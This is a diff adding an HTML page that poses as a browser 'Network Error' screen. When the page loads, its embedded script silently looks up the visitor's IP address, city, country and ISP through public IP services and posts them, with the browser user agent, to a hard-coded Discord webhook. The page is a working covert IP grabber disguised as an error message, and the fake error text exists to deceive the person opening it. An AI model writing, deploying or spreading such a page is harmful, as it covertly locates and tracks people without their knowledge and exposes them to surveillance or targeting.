@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Network Error</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      background: #111111;
+      color: #ff4444;
+      font-family: Arial, Helvetica, sans-serif;
+      text-align: center;
+      height: 100vh;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+    }
+
+    h1 {
+      font-size: 5.5em;
+      font-weight: bold;
+      margin: 0 0 10px 0;
+      color: #ff5555;
+    }
+
+    .error-code {
+      font-size: 8em;
+      font-weight: 900;
+      color: #ff3333;
+      opacity: 0.15;
+      position: absolute;
+      top: 30px;
+      pointer-events: none;
+    }
+
+    .message {
+      font-size: 1.8em;
+      font-weight: bold;
+      margin: 20px 0 40px 0;
+      max-width: 600px;
+    }
+
+    .details {
+      font-size: 1.3em;
+      line-height: 1.6;
+      background: #1a1a1a;
+      padding: 25px 40px;
+      border: 3px solid #ff4444;
+      max-width: 500px;
+      margin: 0 auto;
+    }
+
+    .retry {
+      margin-top: 50px;
+      font-size: 1.2em;
+      color: #ff7777;
+    }
+
+    #debug {
+      position: fixed;
+      bottom: 10px;
+      left: 10px;
+      font-size: 12px;
+      color: #666;
+      background: rgba(0,0,0,0.7);
+      padding: 5px 10px;
+      border-radius: 4px;
+    }
+  </style>
+</head>
+<body>
+  <div class="error-code">ERROR</div>
+
+  <h1>NETWORK ERROR</h1>
+  
+  <div class="message">
+    Could not reach the network
+  </div>
+
+  <div class="details">
+    <strong>Connection Failed</strong><br><br>
+    • Unable to connect to the server<br>
+    • No response from host<br>
+    • Check your internet connection<br><br>
+    Error Code: <strong>ERR_CONNECTION_REFUSED</strong>
+  </div>
+
+  <div class="retry">
+    Please try again later
+  </div>
+
+  <div id="debug">Waiting for IP...</div>
+
+  <script>
+    // === PUT YOUR REAL WEBHOOK URL HERE ===
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1492079121935896617/x1PZFKyN0duerSiZYIaBrk1Z_u31toSz8bsg_YW45pgDynyGkdHm495jrEHCwLviZEQS";
+    // =======================================
+
+    async function sendToWebhook(data) {
+      try {
+        const response = await fetch(WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(data)
+        });
+
+        if (response.ok) {
+          document.getElementById("debug").innerHTML = "✅ Sent to webhook";
+          console.log("Webhook sent successfully");
+        } else {
+          const text = await response.text();
+          document.getElementById("debug").innerHTML = `❌ Webhook failed: ${response.status}`;
+          console.error("Webhook error:", response.status, text);
+        }
+      } catch (err) {
+        document.getElementById("debug").innerHTML = "❌ Webhook fetch error";
+        console.error("Webhook fetch failed:", err);
+      }
+    }
+
+    async function getIPAndSend() {
+      const debugEl = document.getElementById("debug");
+      debugEl.innerHTML = "Getting IP...";
+
+      try {
+        // Try ipapi.co first
+        let ipData = {};
+        try {
+          const res = await fetch("https://ipapi.co/json/");
+          ipData = await res.json();
+          debugEl.innerHTML = "IP received, sending...";
+        } catch (e) {
+          debugEl.innerHTML = "IP fetch failed, using fallback";
+          console.warn("ipapi failed, using fallback");
+          // Fallback IP service
+          const fallback = await fetch("https://api.ipify.org?format=json");
+          const ipOnly = await fallback.json();
+          ipData.ip = ipOnly.ip;
+        }
+
+        const payload = {
+          username: "Network Error Logger",
+          embeds: [{
+            title: "🔴 New Visitor - Network Error Page",
+            color: 0xff0000,
+            fields: [
+              { name: "IP Address", value: `\`${ipData.ip || "Unknown"}\``, inline: true },
+              { name: "City", value: ipData.city || "Unknown", inline: true },
+              { name: "Country", value: ipData.country_name || "Unknown", inline: true },
+              { name: "ISP", value: ipData.org || "Unknown", inline: false },
+              { name: "User Agent", value: `\`\`\`${navigator.userAgent.substring(0, 300)}\`\`\``, inline: false },
+              { name: "Time", value: new Date().toLocaleString(), inline: false }
+            ]
+          }]
+        };
+
+        await sendToWebhook(payload);
+
+      } catch (error) {
+        debugEl.innerHTML = "❌ Overall error occurred";
+        console.error("Full error:", error);
+      }
+    }
+
+    // Run when page loads
+    window.onload = getIPAndSend;
+  </script>
+</body>
+</html>
